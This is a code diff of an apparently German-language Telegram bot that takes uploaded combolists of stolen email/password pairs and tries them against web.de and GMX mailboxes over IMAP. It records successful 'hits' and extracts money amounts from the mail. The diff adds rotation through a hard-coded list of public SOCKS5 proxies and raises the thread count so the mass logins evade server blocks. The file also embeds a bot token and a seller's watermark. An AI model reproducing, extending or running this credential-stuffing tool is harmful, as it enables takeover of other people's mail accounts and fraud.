@@ -10,6 +10,8 @@ import imaplib
 import email
 import urllib.request
 import requests
+import socks
+import socket
 from datetime import datetime
 from email.header import decode_header
 from concurrent.futures import ThreadPoolExecutor
@@ -27,6 +29,71 @@ except ImportError:
 BOT_TOKEN = "9047443624:AAHC7YDdsOT5AKzJviUwZkYP1Tj8NR2piFk"
 OWNER_TG_ID = 9237076272
 RENDER_URL = "https://teli-bot-dpoa.onrender.com"
+
+# ==========================================
+# DEINE PROXYS (Hier reinkopiert)
+# ==========================================
+PROXIES = [
+    "47.91.120.190:13", "36.64.193.226:8080", "47.119.22.92:3128", "8.211.194.78:55443",
+    "8.130.90.177:7890", "192.111.130.5:17002", "98.170.57.249:4145", "8.211.194.85:100",
+    "184.181.217.194:4145", "104.222.245.104:20183", "47.251.87.74:8000", "167.99.3.26:5880",
+    "216.105.143.146:4145", "184.185.2.12:4145", "192.252.209.155:14455", "8.215.3.250:9797",
+    "167.99.3.26:7602", "47.250.155.254:8888", "72.195.34.42:4145", "8.210.17.35:8080",
+    "192.111.129.150:4145", "199.66.182.232:4145", "174.75.211.222:4145", "8.211.195.139:999",
+    "37.9.4.101:1088", "47.237.107.41:135", "192.111.129.145:16894", "198.8.94.170:4145",
+    "47.76.144.139:81", "69.87.200.101:20000", "8.211.49.86:1088", "47.89.159.212:6379",
+    "184.178.172.11:4145", "167.99.3.26:5951", "98.190.239.3:4145", "24.249.199.12:4145",
+    "192.252.216.81:4145", "149.129.226.9:8090", "68.71.251.134:4145", "8.220.141.8:45",
+    "8.221.138.111:9000", "184.170.251.30:11288", "121.169.46.116:1090", "111.119.162.248:10988",
+    "149.129.255.179:80", "104.222.242.132:20167", "104.222.242.132:20106", "184.178.172.25:15291",
+    "111.119.162.248:10904", "47.250.177.202:3129", "47.238.134.126:51", "111.119.162.248:10913",
+    "104.200.135.46:4145", "104.222.242.132:20000", "184.182.240.12:4145", "72.194.42.131:4145",
+    "47.92.82.167:3129", "72.207.109.5:4145", "198.8.94.174:39078", "107.152.98.5:4145",
+    "174.77.111.196:4145", "184.181.217.201:4145", "103.88.234.239:40004", "89.33.93.134:30000",
+    "98.188.47.150:4145", "104.222.245.104:20167", "8.218.41.24:8099", "184.181.217.206:4145",
+    "104.200.152.30:4145", "8.211.200.183:100", "184.170.249.65:4145", "184.178.172.13:15311",
+    "192.252.211.197:14921", "192.252.214.17:4145", "111.119.162.248:10980", "72.195.114.169:4145",
+    "68.71.241.33:4145", "98.175.31.195:4145", "72.37.216.68:4145", "8.220.204.215:8080",
+    "162.253.68.97:4145", "107.181.161.81:4145", "47.238.60.156:3129", "66.42.224.229:41679",
+    "47.116.210.163:9098", "174.77.111.198:49547", "174.64.199.82:4145", "111.119.162.248:10996",
+    "70.166.167.55:57745", "98.188.47.132:4145", "199.66.182.243:4145", "184.181.217.210:4145",
+    "142.54.228.193:4145", "216.105.130.131:4145", "72.49.49.11:31034", "43.250.173.32:1080",
+    "184.178.172.23:4145", "68.71.243.14:4145", "24.249.199.4:4145", "216.105.128.144:4145",
+    "192.252.210.233:4145", "87.76.1.80:8080", "142.54.239.1:4145", "192.252.215.2:4145",
+    "8.130.37.235:1081", "198.8.84.3:4145", "111.119.162.248:10910", "111.119.162.248:10975",
+    "184.178.172.14:4145", "98.170.57.231:4145", "47.238.60.156:80", "68.71.254.6:4145",
+    "158.101.152.7:7890", "199.58.184.97:4145", "72.194.42.156:4145", "184.181.217.220:4145",
+    "183.60.148.6:20000", "184.178.172.3:4145", "192.111.130.2:4145", "8.219.94.23:7890",
+    "186.26.95.249:61445", "8.220.204.215:4002", "98.170.57.241:4145", "184.181.178.33:4145",
+    "192.252.208.70:14282", "184.178.172.28:15294", "72.195.34.58:4145", "142.54.226.214:4145",
+    "98.191.0.37:4145", "8.211.42.167:8181", "174.75.211.193:4145", "199.66.183.251:4145",
+    "67.201.59.70:4145", "142.54.236.97:4145", "184.178.172.18:15280", "144.24.72.155:20202",
+    "72.205.0.93:4145", "68.71.245.206:4145", "192.252.208.67:14287", "45.61.188.134:44499",
+    "72.207.113.97:4145", "98.175.31.222:4145", "192.111.135.17:18302", "8.218.48.35:8099",
+    "192.111.137.34:18765", "65.21.252.66:10813", "208.102.51.6:58208", "72.195.34.60:27391",
+    "67.201.35.145:4145", "184.182.240.211:4145", "168.110.106.228:20202", "184.178.172.17:4145",
+    "192.111.138.29:4145", "216.68.128.121:4145", "206.220.175.2:4145", "184.178.172.26:4145",
+    "121.43.109.88:8080", "184.178.172.5:15303", "46.232.249.209:40001", "72.195.34.41:4145",
+    "8.211.200.183:84", "8.221.141.88:8010", "72.207.33.64:4145", "174.64.199.79:4145",
+    "72.206.74.126:4145", "98.191.0.47:4145", "69.87.200.101:20202", "47.121.183.107:31281",
+    "192.111.137.35:4145", "184.170.248.5:4145", "70.166.167.38:57728", "68.1.210.163:4145",
+    "199.66.183.226:4145", "47.91.109.17:5060", "69.61.200.104:36181", "184.181.217.213:4145",
+    "142.54.231.38:4145"
+]
+
+PROXY_IDX = 0
+PROXY_LOCK = threading.Lock()
+
+def get_next_proxy():
+    global PROXY_IDX
+    with PROXY_LOCK:
+        p_str = PROXIES[PROXY_IDX % len(PROXIES)]
+        PROXY_IDX += 1
+    try:
+        ip, port = p_str.split(':')
+        return ip, int(port)
+    except:
+        return None
 
 FIXED_SERVERS = {
     "web.de": "imap.web.de", "gmx.de": "imap.gmx.net", "gmx.net": "imap.gmx.net",
@@ -179,16 +246,31 @@ def check_account(e, p, mode_key, retries=2):
     config = MODES[mode_key]
     server = get_imap_server(e)
     if not server: return e, p, False, "Unsupported", None
+    
     for attempt in range(retries):
         try:
-            imap = imaplib.IMAP4_SSL(server, timeout=15)
+            proxy = get_next_proxy()
+            if proxy:
+                ip, port = proxy
+                sock = socks.socksocket()
+                sock.set_proxy(socks.SOCKS5, ip, port)
+                sock.settimeout(15)
+                sock.connect((server, 993))
+                
+                imap = imaplib.IMAP4_SSL(server)
+                imap.sock = sock
+                imap.file = sock.makefile('rb')
+            else:
+                imap = imaplib.IMAP4_SSL(server, timeout=15)
+                
             imap.login(e, p)
             imap.select("inbox")
             break
         except imaplib.IMAP4.error: return e, p, False, "Bad Login", None
         except Exception:
             if attempt == retries - 1: return e, p, False, "Server Block/Timeout", None
-            time.sleep(2)
+            time.sleep(1)
+
     check_list = [mode_key] if config["name"] != "ALLES" else list(MODES.keys())[:-1]
     for m_key in check_list:
         cfg = MODES[m_key]
@@ -227,7 +309,6 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
     ACTIVE_JOBS[job_id] = {"stop": False, "stats": {"checked": 0, "hits": 0, "money": 0.0, "errors": 0}, "start_time": time.time()}
     hits_file = f"hits_{job_id}_{mode}.txt"
     
-    # Watermark einfügen
     with open(hits_file, "w", encoding="utf-8") as f:
         f.write("Erstellt von Verkäufer119 Coder Er ist zurück euer Abi\n\n")
 
@@ -243,7 +324,6 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
             if hit:
                 ACTIVE_JOBS[job_id]["stats"]["hits"] += 1
                 
-                # Money extraction (wenn Betrag in extra steht)
                 money_val = 0.0
                 m = re.search(r"([0-9]+[.,][0-9]{2})", extra)
                 if m: money_val = float(m.group(1).replace(',', '.'))
@@ -259,7 +339,7 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
                 if extra not in ["Bad Login", "Keine Mail"]:
                     ACTIVE_JOBS[job_id]["stats"]["errors"] += 1
 
-    with ThreadPoolExecutor(max_workers=20) as ex:
+    with ThreadPoolExecutor(max_workers=50) as ex: # 50 Threads für Proxy-Rotation
         futs = [ex.submit(worker, e, p) for e, p in accounts]
         last_update = time.time()
         
@@ -267,7 +347,6 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
             time.sleep(1)
             
             if ACTIVE_JOBS[job_id]["stop"]:
-                # UI STOP SCREEN
                 s = ACTIVE_JOBS[job_id]["stats"]
                 elapsed = int(time.time() - ACTIVE_JOBS[job_id]["start_time"])
                 text = (
@@ -292,7 +371,6 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
                 elapsed = int(time.time() - ACTIVE_JOBS[job_id]["start_time"])
                 bar = make_bar(pct)
                 
-                # UI LIVE SCREEN
                 text = (
                     "╔══════════════════════╗\n"
                     "║ 🚀 <b>CHECK LÄUFT</b> 🚀 ║\n"
@@ -312,7 +390,6 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
     s = ACTIVE_JOBS[job_id]["stats"]
     if not ACTIVE_JOBS[job_id]["stop"]:
         elapsed = int(time.time() - ACTIVE_JOBS[job_id]["start_time"])
-        # UI FINISH SCREEN
         text = (
             "╔══════════════════════╗\n"
             "║ ✅ <b>CHECK BEENDET</b> ║\n"
@@ -351,7 +428,6 @@ async def telegram_webhook(request: Request):
     if "message" in upd:
         msg = upd["message"]; chat_id = msg["chat"]["id"]; text = msg.get("text", "")
         
-        # MENU BEFEHL
         if text.startswith("/start") or text.startswith("/menu"):
             kb = [
                 [{"text": "📂 Combolist laden", "callback_data": "upload"}],
@@ -396,7 +472,6 @@ async def telegram_webhook(request: Request):
                 
                 USER_STATE[chat_id] = {"accounts": accounts}
                 
-                # UI MODE SCREEN
                 text = (
                     "📁 <b>Datei analysiert!</b>\n\n"
                     f"✅ <b>{len(accounts):,}</b> valide Accounts.\n"
